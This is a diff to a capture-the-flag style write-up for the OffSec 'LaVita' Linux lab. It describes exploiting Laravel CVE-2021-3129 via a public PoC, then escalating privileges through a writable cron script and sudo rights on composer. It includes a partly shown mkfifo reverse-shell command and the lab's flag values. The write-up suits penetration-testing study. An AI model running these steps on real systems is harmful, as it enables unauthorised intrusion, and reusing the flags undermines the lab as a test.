@@ -2,18 +2,15 @@
 
 
 # Overview 
----
 - **Difficulty**: Intermediate
 - **Community Rating**: Hard
 - **Platform**: Linux
 - **Link**: https://portal.offsec.com/machine/lavita-150736/overview/details
 
 ## Resolution Summary 
----
 An exposed `Register` portal allowed us to gain an authenticated access to the web application on port 80. This access permitted us to enabled the `DEBUG` mode on the Laravel application, leading to the exploitation of CVE-2021-3129, granting us a foothold on the target. Afterwards, we comprised the `skunk` user by abusing a writable binary that they were running in a cron job. Finally, we abused `sudo` privileges on the `composer` binary by combining it with a wildcard abuse. 
 
 # Information Gathering 
----
 - First of all, we performed an Nmap scan in order to reveal available services on the target. We discovered a web application running on port 80:
 ```bash
 sudo nmap 192.168.194.38 -p- -vv
@@ -60,7 +57,6 @@ http://192.168.194.38/home
 
 
 # Exploitation
----
 - Having debug mode enabled on Laravel `8.4.0`, we could exploit `CVE-2021-3129`,  a RCE exploit.
 - Using the following [PoC](https://github.com/joshuavanderpoll/CVE-2021-3129), we could confirm that we had RCE on the target: 
 ```bash
@@ -86,7 +82,6 @@ python3 CVE-2021-3129.py --host http://192.168.194.38 --exec 'rm /tmp/f;mkfifo /
 
 
 # Privilege Escalation
----
 - After having a shell session, we transferred the `pspy64` binary to the target in order to inspect running cronjobs. We noticed that the `skunk` user (1001) was executing a PHP script we had full permissions over: 
 ```bash
 ./pspy64 -pf -i 1000
@@ -153,7 +148,6 @@ cat /home/skunk/local.txt && cat /root/proof.txt && id && ip a
 
 
 # Trophy 
----
 **local.txt → `9289f4ff97be6843170e0e8c59a4894a`**  
 
 **proof.txt → `0e822e9b3d1a2961c97957614634a813`**
